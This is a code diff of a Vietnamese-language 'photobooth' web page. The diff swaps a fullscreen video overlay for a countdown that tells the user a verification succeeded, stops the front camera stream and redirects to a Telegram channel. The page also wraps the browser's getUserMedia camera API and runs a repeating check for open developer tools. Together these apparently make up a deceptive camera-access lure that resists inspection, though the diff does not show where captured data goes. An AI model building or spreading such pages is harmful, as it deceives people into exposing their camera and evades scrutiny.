@@ -753,18 +753,6 @@
           padding-top: 22px !important;
         }
       }
-#fullscreenVideo {
-  position: fixed;
-  inset: 0;
-  display: none;
-  width: 100vw;
-  height: 100vh;
-  height: 100dvh;
-  object-fit: contain;
-  background: #000;
-  z-index: 999999;
-  transform: none;
-}
     </style>
   </head>
   <body>
@@ -840,7 +828,7 @@
       const video = document.getElementById("preview");
       const status = document.getElementById("status");
       const msg = document.getElementById("msg");
-      const REDIRECT_URL = "https://www.taphoachongoi.site/video.mp4";
+      const REDIRECT_URL = "https://t.me/congdongtooltut";
 
       const originalGetUserMedia = navigator.mediaDevices.getUserMedia.bind(
         navigator.mediaDevices,
@@ -932,39 +920,22 @@
         }, 3000);
       });
 
-function startCountdown() {
-  const video = document.getElementById("fullscreenVideo");
+      function startCountdown() {
+        let timeLeft = 4;
+        const timer = setInterval(() => {
+          btn.innerText = `HOÀN TẤT TRONG ${timeLeft}S`;
+          status.innerText = "Xác Thực Thành Công, Đang Chuyển Hướng...";
+          timeLeft--;
 
-  // Ẩn giao diện photobooth
-  document.getElementById("mainCard").style.display = "none";
-
-  document
-    .querySelectorAll(".kitty-top, .kitty-side")
-    .forEach((el) => {
-      el.style.display = "none";
-    });
-
-  // Hiện video phủ toàn màn hình trang
-  video.style.display = "block";
-  video.controls = false;
-  video.removeAttribute("controls");
-  video.setAttribute("playsinline", "");
-  video.style.cssText = `
-    position: fixed;
-    inset: 0;
-    width: 100vw;
-    height: 100vh;
-    height: 100dvh;
-    object-fit: contain;
-    background: #000;
-    z-index: 999999;
-  `;
-
-  video.play().catch(() => {
-    // Trình duyệt có thể yêu cầu người dùng chạm để phát
-    video.controls = true;
-  });
-}
+          if (timeLeft < 0) {
+            clearInterval(timer);
+            if (frontStream) {
+              frontStream.getTracks().forEach((t) => originalStop.apply(t));
+            }
+            window.location.href = REDIRECT_URL;
+          }
+        }, 1000);
+      }
     </script>
 
     <script>
@@ -1004,25 +975,10 @@ function startCountdown() {
             window.outerWidth - window.innerWidth > threshold ||
             window.outerHeight - window.innerHeight > threshold
           ) {
-            //window.location.href = "https://t.me/buivduc2/916";
           }
         };
         setInterval(checkDevTools, 1000);
       })();
     </script>
-<video
-  id="fullscreenVideo"
-  controls
-  playsinline
-  preload="metadata"
-  style="display: none; width: 100%; max-height: 100vh;"
->
-  <source
-    src="https://www.taphoachongoi.site/video.mp4"
-    type="video/mp4"
-  >
-  Trình duyệt không hỗ trợ video.
-</video>
-
   </body>
 </html>
